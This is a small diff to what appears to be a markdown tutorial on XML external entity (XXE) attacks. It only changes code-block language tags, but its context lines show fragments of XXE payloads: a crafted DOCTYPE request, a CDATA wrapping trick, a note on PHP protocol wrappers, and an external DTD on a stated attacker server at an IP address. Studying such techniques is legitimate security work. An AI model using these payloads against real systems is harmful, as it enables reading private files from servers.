@@ -331,7 +331,7 @@ Suppose this XML input containing a reference to an external entity, that can pr
 However, it is limited for attacker by the file must not contain XML special character such as ___<, > and &___. In contrast, in PHP application, they can easily break the limitaion by using __"PHP protocol wrappers"__
 
 ___Request___
-```PHP
+```HTTP
 POST http://example.com/xml.php HTTP/1.1
 <!DOCTYPE foo[
     <!ELEMENT foo ANY>
@@ -349,7 +349,7 @@ ___Response___
 Using ___"![CDATA["___ as charater data, we are also able to include som special charaters in the response message.
 
 __Target server__
-```php
+```HTTP
 <?xml version="1.0" encoding="utf-8"?>
 <!DOCTYPE text[
     <!ENTITY % start "<![CDATA[">
@@ -363,7 +363,7 @@ __Target server__
 Target server is __http://54.200.84.13/parameter.dtd__
 
 __Parameter.dtd on attacker's server__
-```PHP
+```HTTP
 <?xml version="1.0" encoding="utf-8"?><!ENTITY all '%start;%goodies;%end;'>
 ```
 ![picture](direct.png)
